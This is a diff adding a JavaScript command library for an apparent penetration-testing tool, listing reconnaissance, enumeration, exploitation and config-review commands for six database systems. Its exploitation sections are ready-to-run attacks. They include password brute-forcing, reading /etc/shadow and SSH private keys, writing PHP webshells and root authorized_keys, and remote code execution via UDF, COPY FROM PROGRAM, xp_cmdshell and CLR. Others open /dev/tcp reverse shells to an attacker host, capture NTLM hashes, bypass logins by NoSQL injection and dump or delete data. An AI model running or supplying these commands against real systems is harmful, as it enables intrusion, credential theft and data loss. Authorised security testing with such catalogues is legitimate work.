@@ -1,0 +1,216 @@
+// ============================================================
+// NullPath Command Library — Database Technologies
+// Source-backed commands from HackTricks, tool docs, CVE databases
+// ============================================================
+
+export const databaseCommands = {
+  'mysql': {
+    reconnaissance: [
+      { name: 'Nmap MySQL scan', cmd: 'nmap -sV -sC -p 3306 {{target}}', desc: 'MySQL service detection + default scripts', source: 'nmap-docs' },
+      { name: 'Nmap MySQL enum', cmd: 'nmap --script mysql-* -p 3306 {{target}}', desc: 'All MySQL NSE scripts — info, enum, audit, brute', source: 'nmap-docs' },
+      { name: 'MySQL version grab', cmd: 'nmap --script mysql-info -p 3306 {{target}}', desc: 'Grab MySQL version and capabilities', source: 'nmap-docs' },
+    ],
+    enumeration: [
+      { name: 'MySQL connect', cmd: 'mysql -h {{target}} -u {{user}} -p{{password}}', desc: 'Connect to MySQL', source: 'hacktricks' },
+      { name: 'MySQL connect (no pass)', cmd: 'mysql -h {{target}} -u root', desc: 'Try root with no password', source: 'hacktricks' },
+      { name: 'Show databases', cmd: 'mysql -h {{target}} -u {{user}} -p{{password}} -e "SHOW DATABASES;"', desc: 'List all databases', source: 'hacktricks' },
+      { name: 'Show users', cmd: 'mysql -h {{target}} -u {{user}} -p{{password}} -e "SELECT user,host,authentication_string FROM mysql.user;"', desc: 'Dump MySQL user table', source: 'hacktricks' },
+      { name: 'Show grants', cmd: 'mysql -h {{target}} -u {{user}} -p{{password}} -e "SHOW GRANTS;"', desc: 'Show current user privileges', source: 'hacktricks' },
+      { name: 'MySQL variables', cmd: 'mysql -h {{target}} -u {{user}} -p{{password}} -e "SHOW VARIABLES LIKE \'%secure%\'; SHOW VARIABLES LIKE \'%plugin%\';"', desc: 'Check secure_file_priv and plugin directories', source: 'hacktricks' },
+      { name: 'Nmap empty password', cmd: 'nmap --script mysql-empty-password -p 3306 {{target}}', desc: 'Check for MySQL accounts with empty passwords', source: 'nmap-docs' },
+    ],
+    exploitation: [
+      { name: 'Hydra MySQL brute', cmd: 'hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt -P /usr/share/wordlists/rockyou.txt {{target}} mysql -t 4', desc: 'Brute-force MySQL credentials', source: 'hacktricks' },
+      { name: 'LOAD_FILE read', cmd: "SELECT LOAD_FILE('/etc/passwd');", desc: 'Read arbitrary files via LOAD_FILE (requires FILE priv)', source: 'hacktricks' },
+      { name: 'LOAD_FILE SSH key', cmd: "SELECT LOAD_FILE('/root/.ssh/id_rsa');", desc: 'Read SSH private key', source: 'hacktricks' },
+      { name: 'INTO OUTFILE shell', cmd: "SELECT '<?php system($_GET[\"cmd\"]); ?>' INTO OUTFILE '/var/www/html/shell.php';", desc: 'Write PHP webshell to webroot', source: 'hacktricks' },
+      { name: 'INTO DUMPFILE binary', cmd: "SELECT unhex('{{hex_payload}}') INTO DUMPFILE '/usr/lib/mysql/plugin/udf.so';", desc: 'Write binary file for UDF exploitation', source: 'hacktricks' },
+      { name: 'UDF create function', cmd: "CREATE FUNCTION sys_exec RETURNS STRING SONAME 'udf.so';", desc: 'Register UDF shared library function', source: 'hacktricks' },
+      { name: 'UDF execute', cmd: "SELECT sys_exec('id');", desc: 'Execute OS commands via UDF', source: 'hacktricks' },
+      { name: 'MySQL read /etc/shadow', cmd: "SELECT LOAD_FILE('/etc/shadow');", desc: 'Attempt to read shadow file (MySQL runs as mysql user)', source: 'hacktricks' },
+      { name: 'Hash dump', cmd: "SELECT user,password FROM mysql.user; -- MySQL 5.6\nSELECT user,authentication_string FROM mysql.user; -- MySQL 5.7+", desc: 'Dump MySQL password hashes for offline cracking', source: 'hacktricks' },
+      { name: 'MySQL reverse shell', cmd: "\\! bash -i >& /dev/tcp/{{lhost}}/{{lport}} 0>&1", desc: 'Reverse shell from MySQL CLI using system command', source: 'hacktricks' },
+      { name: 'MSF mysql_sql', cmd: 'msfconsole -x "use auxiliary/admin/mysql/mysql_sql; set RHOSTS {{target}}; set USERNAME root; set PASSWORD {{password}}; set SQL \\"SELECT LOAD_FILE(\'/etc/passwd\')\\"; run"', desc: 'Metasploit MySQL SQL execution', source: 'exploit-db' },
+    ],
+    configReview: [
+      { name: 'MySQL config', cmd: 'cat /etc/mysql/my.cnf /etc/mysql/mysql.conf.d/mysqld.cnf 2>/dev/null', desc: 'Read MySQL configuration', source: 'cis-benchmarks' },
+      { name: 'Check bind-address', cmd: "grep 'bind-address' /etc/mysql/my.cnf", desc: 'Check if MySQL is bound to all interfaces', source: 'cis-benchmarks' },
+      { name: 'Check security settings', cmd: "grep -i 'local-infile\\|secure-file-priv\\|skip-grant-tables' /etc/mysql/my.cnf", desc: 'Check security-relevant settings', source: 'cis-benchmarks' },
+      { name: 'MySQL data dir', cmd: "mysql -e \"SHOW VARIABLES LIKE 'datadir';\"", desc: 'Find MySQL data directory', source: 'hacktricks' },
+    ],
+  },
+
+  'postgresql': {
+    reconnaissance: [
+      { name: 'Nmap PostgreSQL', cmd: 'nmap -sV -sC -p 5432 {{target}}', desc: 'PostgreSQL service detection', source: 'nmap-docs' },
+      { name: 'Nmap PG scripts', cmd: 'nmap --script pgsql-brute -p 5432 {{target}}', desc: 'PostgreSQL brute-force script', source: 'nmap-docs' },
+    ],
+    enumeration: [
+      { name: 'psql connect', cmd: 'psql -h {{target}} -U {{user}} -d {{database}}', desc: 'Connect to PostgreSQL', source: 'hacktricks' },
+      { name: 'psql no password', cmd: 'psql -h {{target}} -U postgres', desc: 'Try postgres user with no password (trust auth)', source: 'hacktricks' },
+      { name: 'List databases', cmd: 'psql -h {{target}} -U {{user}} -c "\\\\l"', desc: 'List all databases', source: 'hacktricks' },
+      { name: 'List tables', cmd: 'psql -h {{target}} -U {{user}} -d {{database}} -c "\\\\dt"', desc: 'List tables in current database', source: 'hacktricks' },
+      { name: 'List users', cmd: 'psql -h {{target}} -U {{user}} -c "SELECT usename,usecreatedb,usesuper FROM pg_user;"', desc: 'List PostgreSQL users and privileges', source: 'hacktricks' },
+      { name: 'Current user', cmd: "psql -h {{target}} -U {{user}} -c \"SELECT current_user, session_user;\"", desc: 'Check current user context', source: 'hacktricks' },
+      { name: 'Show pg_hba.conf', cmd: "psql -h {{target}} -U {{user}} -c \"SELECT * FROM pg_hba_file_rules;\"", desc: 'Read pg_hba.conf authentication rules (PostgreSQL 10+)', source: 'hacktricks' },
+      { name: 'Server version', cmd: "psql -h {{target}} -U {{user}} -c \"SELECT version();\"", desc: 'Get PostgreSQL version', source: 'hacktricks' },
+      { name: 'List extensions', cmd: "psql -h {{target}} -U {{user}} -c \"SELECT * FROM pg_extension;\"", desc: 'List installed extensions (look for plpython, plperl)', source: 'hacktricks' },
+    ],
+    exploitation: [
+      { name: 'Hydra PG brute', cmd: 'hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt -P /usr/share/wordlists/rockyou.txt {{target}} postgres -t 4', desc: 'Brute-force PostgreSQL credentials', source: 'hacktricks' },
+      { name: 'COPY file read', cmd: "CREATE TABLE temp(content text); COPY temp FROM '/etc/passwd'; SELECT * FROM temp;", desc: 'Read files via COPY (requires superuser)', source: 'hacktricks' },
+      { name: 'COPY file write', cmd: "COPY (SELECT '<?php system($_GET[\"cmd\"]); ?>') TO '/var/www/html/shell.php';", desc: 'Write PHP webshell via COPY TO', source: 'hacktricks' },
+      { name: 'pg_read_file', cmd: "SELECT pg_read_file('/etc/passwd');", desc: 'Read files via pg_read_file (superuser)', source: 'hacktricks' },
+      { name: 'pg_read_binary_file', cmd: "SELECT pg_read_binary_file('/etc/passwd');", desc: 'Read binary files', source: 'hacktricks' },
+      { name: 'Command exec — COPY', cmd: "COPY cmd_output FROM PROGRAM 'id';", desc: 'Execute OS commands via COPY FROM PROGRAM (PG 9.3+)', source: 'hacktricks' },
+      { name: 'RCE via PL/Python', cmd: "CREATE EXTENSION plpythonu; CREATE FUNCTION cmd(c text) RETURNS text AS $$ import subprocess; return subprocess.check_output(c, shell=True).decode() $$ LANGUAGE plpythonu; SELECT cmd('id');", desc: 'RCE via PL/Python extension', source: 'hacktricks' },
+      { name: 'RCE via PL/Perl', cmd: "CREATE EXTENSION plperlu; CREATE FUNCTION cmd(text) RETURNS text AS $$ return `$_[0]` $$ LANGUAGE plperlu; SELECT cmd('id');", desc: 'RCE via PL/Perl extension', source: 'hacktricks' },
+      { name: 'Large object file read', cmd: "SELECT lo_import('/etc/passwd'); SELECT lo_get({{oid}});", desc: 'Read files via large objects', source: 'hacktricks' },
+      { name: 'Large object file write', cmd: "SELECT lo_from_bytea(0, '{{payload_hex}}'); SELECT lo_export({{oid}}, '/tmp/shell.sh');", desc: 'Write files via large objects', source: 'hacktricks' },
+      { name: 'Hash dump', cmd: "SELECT usename, passwd FROM pg_shadow;", desc: 'Dump PostgreSQL password hashes', source: 'hacktricks' },
+      { name: 'MSF pg_exec', cmd: 'msfconsole -x "use exploit/multi/postgres/postgres_copy_from_program_cmd_exec; set RHOSTS {{target}}; set USERNAME postgres; set PASSWORD {{password}}; set LHOST {{lhost}}; run"', desc: 'Metasploit PG COPY FROM PROGRAM RCE', source: 'exploit-db' },
+    ],
+    configReview: [
+      { name: 'pg_hba.conf', cmd: 'cat /etc/postgresql/*/main/pg_hba.conf', desc: 'Host-based authentication configuration', source: 'cis-benchmarks' },
+      { name: 'postgresql.conf', cmd: 'cat /etc/postgresql/*/main/postgresql.conf', desc: 'Main PostgreSQL configuration', source: 'cis-benchmarks' },
+      { name: 'Check listen addresses', cmd: "grep 'listen_addresses' /etc/postgresql/*/main/postgresql.conf", desc: 'Check if listening on all interfaces', source: 'cis-benchmarks' },
+      { name: 'Check SSL', cmd: "grep 'ssl' /etc/postgresql/*/main/postgresql.conf", desc: 'Check SSL configuration', source: 'cis-benchmarks' },
+    ],
+  },
+
+  'redis': {
+    reconnaissance: [
+      { name: 'Nmap Redis', cmd: 'nmap -sV -sC -p 6379 {{target}}', desc: 'Redis service detection', source: 'nmap-docs' },
+      { name: 'Nmap Redis scripts', cmd: 'nmap --script redis-* -p 6379 {{target}}', desc: 'All Redis NSE scripts — info, brute', source: 'nmap-docs' },
+      { name: 'redis-cli ping', cmd: 'redis-cli -h {{target}} PING', desc: 'Test Redis connectivity (PONG = no auth)', source: 'hacktricks' },
+    ],
+    enumeration: [
+      { name: 'Redis info', cmd: 'redis-cli -h {{target}} INFO', desc: 'Full Redis server information — version, OS, memory, clients', source: 'hacktricks' },
+      { name: 'Redis config', cmd: 'redis-cli -h {{target}} CONFIG GET *', desc: 'Dump all Redis configuration', source: 'hacktricks' },
+      { name: 'List all keys', cmd: 'redis-cli -h {{target}} KEYS "*"', desc: 'List all keys in the database', source: 'hacktricks' },
+      { name: 'Dump all data', cmd: 'redis-cli -h {{target}} --scan --pattern "*" | while read key; do echo "KEY: $key"; redis-cli -h {{target}} GET "$key" 2>/dev/null || redis-cli -h {{target}} HGETALL "$key" 2>/dev/null; done', desc: 'Iterate and dump all key values', source: 'hacktricks' },
+      { name: 'Database count', cmd: 'redis-cli -h {{target}} CONFIG GET databases', desc: 'Get number of configured databases', source: 'hacktricks' },
+      { name: 'Select database', cmd: 'redis-cli -h {{target}} SELECT {{db_number}}', desc: 'Switch to specific database', source: 'hacktricks' },
+      { name: 'Key type check', cmd: 'redis-cli -h {{target}} TYPE {{key}}', desc: 'Check the data type of a key', source: 'hacktricks' },
+      { name: 'DBSIZE', cmd: 'redis-cli -h {{target}} DBSIZE', desc: 'Count keys in current database', source: 'hacktricks' },
+      { name: 'Client list', cmd: 'redis-cli -h {{target}} CLIENT LIST', desc: 'Show connected clients', source: 'hacktricks' },
+      { name: 'Check auth', cmd: 'redis-cli -h {{target}} -a {{password}} INFO', desc: 'Connect with password', source: 'hacktricks' },
+    ],
+    exploitation: [
+      { name: 'SSH key write', cmd: '(echo -e "\\n\\n"; cat ~/.ssh/id_rsa.pub; echo -e "\\n\\n") > /tmp/foo.txt\nredis-cli -h {{target}} flushall\ncat /tmp/foo.txt | redis-cli -h {{target}} -x set crackit\nredis-cli -h {{target}} config set dir /root/.ssh/\nredis-cli -h {{target}} config set dbfilename "authorized_keys"\nredis-cli -h {{target}} save', desc: 'Write SSH public key to authorized_keys — SSH as root', source: 'hacktricks' },
+      { name: 'Crontab reverse shell', cmd: 'redis-cli -h {{target}} set cron_shell "\\n\\n*/1 * * * * /bin/bash -i >& /dev/tcp/{{lhost}}/{{lport}} 0>&1\\n\\n"\nredis-cli -h {{target}} config set dir /var/spool/cron/crontabs/\nredis-cli -h {{target}} config set dbfilename root\nredis-cli -h {{target}} save', desc: 'Write crontab entry for reverse shell', source: 'hacktricks' },
+      { name: 'Webshell write', cmd: 'redis-cli -h {{target}} set webshell "<?php system($_GET[\'cmd\']); ?>"\nredis-cli -h {{target}} config set dir /var/www/html/\nredis-cli -h {{target}} config set dbfilename shell.php\nredis-cli -h {{target}} save', desc: 'Write PHP webshell to webroot', source: 'hacktricks' },
+      { name: 'Module load RCE', cmd: 'redis-cli -h {{target}} MODULE LOAD /tmp/exp.so\nredis-cli -h {{target}} system.exec "id"', desc: 'Load malicious module for command execution', source: 'hacktricks' },
+      { name: 'Redis Rogue Server', cmd: 'python3 redis-rogue-server.py --rhost {{target}} --rport 6379 --lhost {{lhost}} --lport {{lport}}', desc: 'Redis Rogue Server — RCE via master-slave replication', source: 'hacktricks' },
+      { name: 'Lua sandbox escape', cmd: 'redis-cli -h {{target}} EVAL "dofile(\'/etc/passwd\')" 0', desc: 'Lua sandbox escape to read files (older Redis versions)', source: 'hacktricks' },
+      { name: 'Hydra Redis brute', cmd: 'hydra -P /usr/share/wordlists/rockyou.txt {{target}} redis -t 4', desc: 'Brute-force Redis password', source: 'hacktricks' },
+      { name: 'Nmap Redis brute', cmd: 'nmap --script redis-brute -p 6379 {{target}}', desc: 'Redis password brute-force via Nmap', source: 'nmap-docs' },
+    ],
+    configReview: [
+      { name: 'redis.conf', cmd: 'cat /etc/redis/redis.conf /etc/redis.conf 2>/dev/null', desc: 'Main Redis configuration', source: 'hacktricks' },
+      { name: 'Check requirepass', cmd: "grep 'requirepass' /etc/redis/redis.conf", desc: 'Check if password is set', source: 'cis-benchmarks' },
+      { name: 'Check bind', cmd: "grep 'bind' /etc/redis/redis.conf", desc: 'Check bind address', source: 'cis-benchmarks' },
+      { name: 'Check protected-mode', cmd: "grep 'protected-mode' /etc/redis/redis.conf", desc: 'Check protected mode', source: 'cis-benchmarks' },
+      { name: 'Rename dangerous cmds', cmd: "grep 'rename-command' /etc/redis/redis.conf", desc: 'Check if dangerous commands are renamed', source: 'cis-benchmarks' },
+    ],
+  },
+
+  'mongodb': {
+    reconnaissance: [
+      { name: 'Nmap MongoDB', cmd: 'nmap -sV -sC -p 27017 {{target}}', desc: 'MongoDB service detection', source: 'nmap-docs' },
+      { name: 'Nmap MongoDB scripts', cmd: 'nmap --script mongodb-* -p 27017 {{target}}', desc: 'All MongoDB NSE scripts', source: 'nmap-docs' },
+    ],
+    enumeration: [
+      { name: 'mongosh connect', cmd: 'mongosh {{target}}:27017', desc: 'Connect to MongoDB (no auth)', source: 'hacktricks' },
+      { name: 'mongosh with auth', cmd: 'mongosh {{target}}:27017 -u {{user}} -p {{password}} --authenticationDatabase admin', desc: 'Connect with credentials', source: 'hacktricks' },
+      { name: 'Show databases', cmd: 'mongosh {{target}}:27017 --eval "show dbs"', desc: 'List all databases', source: 'hacktricks' },
+      { name: 'Show collections', cmd: 'mongosh {{target}}:27017/{{database}} --eval "show collections"', desc: 'List collections in database', source: 'hacktricks' },
+      { name: 'Dump all data', cmd: 'mongosh {{target}}:27017/{{database}} --eval "db.getCollectionNames().forEach(function(c){print(c);db[c].find().forEach(printjson)})"', desc: 'Dump all documents from all collections', source: 'hacktricks' },
+      { name: 'mongodump full', cmd: 'mongodump --host {{target}} --port 27017 -o dump/', desc: 'Full binary dump of all databases', source: 'hacktricks' },
+      { name: 'List users', cmd: 'mongosh {{target}}:27017/admin --eval "db.system.users.find().pretty()"', desc: 'List MongoDB users', source: 'hacktricks' },
+      { name: 'Server status', cmd: 'mongosh {{target}}:27017 --eval "db.serverStatus()"', desc: 'Get server status and metrics', source: 'hacktricks' },
+    ],
+    exploitation: [
+      { name: 'NoSQL injection auth bypass', cmd: "curl -X POST http://{{target}}/login -H 'Content-Type: application/json' -d '{\"username\":{\"$ne\":\"\"},\"password\":{\"$ne\":\"\"}}'", desc: 'MongoDB operator injection — bypass authentication', source: 'hacktricks' },
+      { name: 'NoSQL injection regex', cmd: "curl -X POST http://{{target}}/login -H 'Content-Type: application/json' -d '{\"username\":{\"$regex\":\"^admin\"},\"password\":{\"$ne\":\"\"}}'", desc: 'Regex-based NoSQL injection', source: 'payloadsallthethings' },
+      { name: 'NoSQL blind extraction', cmd: "curl -X POST http://{{target}}/login -H 'Content-Type: application/json' -d '{\"username\":\"admin\",\"password\":{\"$regex\":\"^a\"}}'", desc: 'Character-by-character password extraction', source: 'payloadsallthethings' },
+      { name: 'NoSQL injection URL', cmd: "curl 'http://{{target}}/search?username[$ne]=&password[$ne]='", desc: 'Query string NoSQL injection', source: 'hacktricks' },
+      { name: 'JS injection', cmd: "curl -X POST http://{{target}}/api -H 'Content-Type: application/json' -d '{\"$where\":\"this.username == \\\"admin\\\" && this.password.match(/^a.*/)\"}' ", desc: 'JavaScript injection in $where clause', source: 'hacktricks' },
+    ],
+    configReview: [
+      { name: 'mongod.conf', cmd: 'cat /etc/mongod.conf', desc: 'Main MongoDB configuration', source: 'cis-benchmarks' },
+      { name: 'Check auth', cmd: "grep 'authorization\\|auth\\|security' /etc/mongod.conf", desc: 'Check if auth is enabled', source: 'cis-benchmarks' },
+      { name: 'Check bind IP', cmd: "grep 'bindIp' /etc/mongod.conf", desc: 'Check bind address', source: 'cis-benchmarks' },
+    ],
+  },
+
+  'elasticsearch': {
+    reconnaissance: [
+      { name: 'Nmap Elasticsearch', cmd: 'nmap -sV -p 9200,9300 {{target}}', desc: 'Elasticsearch service detection', source: 'nmap-docs' },
+      { name: 'curl cluster info', cmd: 'curl -s http://{{target}}:9200/', desc: 'Get cluster name, version, Lucene version', source: 'hacktricks' },
+    ],
+    enumeration: [
+      { name: 'List all indices', cmd: 'curl -s http://{{target}}:9200/_cat/indices?v', desc: 'List all indices with document counts and sizes', source: 'hacktricks' },
+      { name: 'Cluster health', cmd: 'curl -s http://{{target}}:9200/_cluster/health?pretty', desc: 'Cluster health status', source: 'hacktricks' },
+      { name: 'Node info', cmd: 'curl -s http://{{target}}:9200/_nodes?pretty', desc: 'Detailed node information', source: 'hacktricks' },
+      { name: 'Dump index', cmd: 'curl -s http://{{target}}:9200/{{index}}/_search?pretty&size=1000', desc: 'Dump up to 1000 documents from an index', source: 'hacktricks' },
+      { name: 'Search all', cmd: 'curl -s http://{{target}}:9200/_search?pretty&q=*', desc: 'Search across all indices', source: 'hacktricks' },
+      { name: 'Index mapping', cmd: 'curl -s http://{{target}}:9200/{{index}}/_mapping?pretty', desc: 'Get field mapping for an index', source: 'hacktricks' },
+      { name: 'List plugins', cmd: 'curl -s http://{{target}}:9200/_cat/plugins', desc: 'List installed plugins', source: 'hacktricks' },
+      { name: 'Cluster settings', cmd: 'curl -s http://{{target}}:9200/_cluster/settings?pretty', desc: 'Cluster-wide settings', source: 'hacktricks' },
+      { name: 'Search for passwords', cmd: "curl -s http://{{target}}:9200/_search?pretty -d '{\"query\":{\"match\":{\"_all\":\"password\"}}}'", desc: 'Search for password-related data across all indices', source: 'hacktricks' },
+      { name: 'Kibana check', cmd: 'curl -s http://{{target}}:5601/api/status', desc: 'Check if Kibana is accessible', source: 'hacktricks' },
+    ],
+    exploitation: [
+      { name: 'Groovy RCE (old)', cmd: "curl -s http://{{target}}:9200/_search?pretty -d '{\"script_fields\":{\"cmd\":{\"script\":\"java.lang.Runtime.getRuntime().exec(\\\"id\\\").text\"}}}'", desc: 'Groovy script RCE — Elasticsearch < 1.4.3', source: 'hacktricks', cve: 'CVE-2015-1427' },
+      { name: 'Create index', cmd: "curl -X PUT http://{{target}}:9200/test_index", desc: 'Test write access — create an index', source: 'hacktricks' },
+      { name: 'Delete index', cmd: "curl -X DELETE http://{{target}}:9200/{{index}}", desc: 'Delete an index (destructive!)', source: 'hacktricks' },
+      { name: 'Kibana console RCE', cmd: "# Kibana → Dev Tools → Console\nPUT /pwned\nPOST /pwned/_doc\n{\"exploit\":\"data\"}", desc: 'If Kibana is accessible, use Dev Tools for arbitrary API calls', source: 'hacktricks' },
+      { name: 'Elasticdump exfil', cmd: 'elasticdump --input=http://{{target}}:9200/{{index}} --output=dump.json --type=data', desc: 'Full data exfiltration using elasticdump tool', source: 'tool-docs' },
+    ],
+    configReview: [
+      { name: 'elasticsearch.yml', cmd: 'cat /etc/elasticsearch/elasticsearch.yml', desc: 'Main Elasticsearch configuration', source: 'cis-benchmarks' },
+      { name: 'Check network host', cmd: "grep 'network.host\\|http.port' /etc/elasticsearch/elasticsearch.yml", desc: 'Check bind address and port', source: 'cis-benchmarks' },
+      { name: 'Check security', cmd: "grep 'xpack.security' /etc/elasticsearch/elasticsearch.yml", desc: 'Check if X-Pack security is enabled', source: 'cis-benchmarks' },
+    ],
+  },
+
+  'mssql': {
+    reconnaissance: [
+      { name: 'Nmap MSSQL', cmd: 'nmap -sV -sC -p 1433 {{target}}', desc: 'MSSQL service detection', source: 'nmap-docs' },
+      { name: 'Nmap MSSQL scripts', cmd: 'nmap --script ms-sql-* -p 1433 {{target}}', desc: 'All MSSQL NSE scripts', source: 'nmap-docs' },
+      { name: 'Nmap MSSQL info', cmd: 'nmap --script ms-sql-info -p 1433 {{target}}', desc: 'MSSQL version and instance info', source: 'nmap-docs' },
+    ],
+    enumeration: [
+      { name: 'impacket-mssqlclient', cmd: 'impacket-mssqlclient {{user}}:{{password}}@{{target}} -windows-auth', desc: 'Connect to MSSQL with Windows authentication', source: 'hacktricks' },
+      { name: 'sqsh connect', cmd: 'sqsh -S {{target}} -U {{user}} -P {{password}}', desc: 'Connect to MSSQL with sqsh', source: 'hacktricks' },
+      { name: 'List databases', cmd: "SELECT name FROM master.dbo.sysdatabases;", desc: 'List all databases', source: 'hacktricks' },
+      { name: 'Current user', cmd: "SELECT SYSTEM_USER; SELECT USER_NAME();", desc: 'Check current user context', source: 'hacktricks' },
+      { name: 'Server info', cmd: "SELECT @@version; SELECT @@servername; SELECT DB_NAME();", desc: 'Server version, name, and current database', source: 'hacktricks' },
+      { name: 'List logins', cmd: "SELECT name, type_desc FROM sys.server_principals;", desc: 'List server-level logins', source: 'hacktricks' },
+      { name: 'Check sysadmin', cmd: "SELECT IS_SRVROLEMEMBER('sysadmin');", desc: 'Check if current user is sysadmin', source: 'hacktricks' },
+      { name: 'List linked servers', cmd: "EXEC sp_linkedservers;", desc: 'List linked servers', source: 'hacktricks' },
+      { name: 'Check impersonation', cmd: "SELECT distinct b.name FROM sys.server_permissions a INNER JOIN sys.server_principals b ON a.grantor_principal_id = b.principal_id WHERE a.permission_name = 'IMPERSONATE';", desc: 'Find users we can impersonate', source: 'hacktricks' },
+    ],
+    exploitation: [
+      { name: 'Hydra MSSQL brute', cmd: 'hydra -L /usr/share/seclists/Usernames/top-usernames-shortlist.txt -P /usr/share/wordlists/rockyou.txt {{target}} mssql -t 4', desc: 'Brute-force MSSQL credentials', source: 'hacktricks' },
+      { name: 'Enable xp_cmdshell', cmd: "EXEC sp_configure 'show advanced options', 1; RECONFIGURE;\nEXEC sp_configure 'xp_cmdshell', 1; RECONFIGURE;", desc: 'Enable xp_cmdshell (requires sysadmin)', source: 'hacktricks' },
+      { name: 'xp_cmdshell exec', cmd: "EXEC xp_cmdshell 'whoami';", desc: 'Execute OS commands via xp_cmdshell', source: 'hacktricks' },
+      { name: 'xp_cmdshell reverse shell', cmd: "EXEC xp_cmdshell 'powershell -e {{base64_payload}}';", desc: 'Reverse shell via xp_cmdshell + PowerShell', source: 'hacktricks' },
+      { name: 'Impersonate user', cmd: "EXECUTE AS LOGIN = 'sa'; SELECT SYSTEM_USER;", desc: 'Impersonate another login (if IMPERSONATE granted)', source: 'hacktricks' },
+      { name: 'Linked server exec', cmd: "EXEC ('xp_cmdshell ''whoami''') AT [{{linked_server}}];", desc: 'Execute commands on linked server', source: 'hacktricks' },
+      { name: 'CLR Assembly RCE', cmd: "-- Upload and register CLR assembly:\nCREATE ASSEMBLY clrshell FROM 0x{{hex_dll}} WITH PERMISSION_SET = UNSAFE;\nCREATE PROCEDURE [dbo].[cmd_exec] @cmd NVARCHAR(4000) AS EXTERNAL NAME [clrshell].[StoredProcedures].[cmd_exec];\nEXEC cmd_exec 'whoami';", desc: 'RCE via CLR assembly (requires TRUSTWORTHY and sysadmin)', source: 'hacktricks' },
+      { name: 'OLE Automation RCE', cmd: "DECLARE @output INT; EXEC sp_oacreate 'wscript.shell', @output OUT; EXEC sp_oamethod @output, 'run', NULL, 'cmd /c whoami > C:\\output.txt';", desc: 'RCE via OLE Automation procedures', source: 'hacktricks' },
+      { name: 'Hash capture via xp_dirtree', cmd: "EXEC xp_dirtree '\\\\{{lhost}}\\share';", desc: 'Capture NTLM hash by forcing UNC path connection — run Responder on lhost', source: 'hacktricks' },
+      { name: 'Hash capture via xp_subdirs', cmd: "EXEC xp_subdirs '\\\\{{lhost}}\\share';", desc: 'Alternative UNC path for hash capture', source: 'hacktricks' },
+      { name: 'Hash dump', cmd: "SELECT name, password_hash FROM sys.sql_logins;", desc: 'Dump SQL Server password hashes', source: 'hacktricks' },
+      { name: 'MSF mssql_exec', cmd: 'msfconsole -x "use auxiliary/admin/mssql/mssql_exec; set RHOSTS {{target}}; set USERNAME sa; set PASSWORD {{password}}; set CMD whoami; run"', desc: 'Metasploit MSSQL command execution', source: 'exploit-db' },
+    ],
+    configReview: [
+      { name: 'Check sa account', cmd: "SELECT name, is_disabled FROM sys.server_principals WHERE name = 'sa';", desc: 'Check if SA account is enabled', source: 'cis-benchmarks' },
+      { name: 'Check xp_cmdshell', cmd: "EXEC sp_configure 'xp_cmdshell';", desc: 'Check xp_cmdshell status', source: 'cis-benchmarks' },
+      { name: 'Check CLR', cmd: "EXEC sp_configure 'clr enabled';", desc: 'Check CLR integration status', source: 'cis-benchmarks' },
+      { name: 'Check audit', cmd: "SELECT * FROM sys.server_audits;", desc: 'Check SQL Server audit configuration', source: 'cis-benchmarks' },
+    ],
+  },
+};
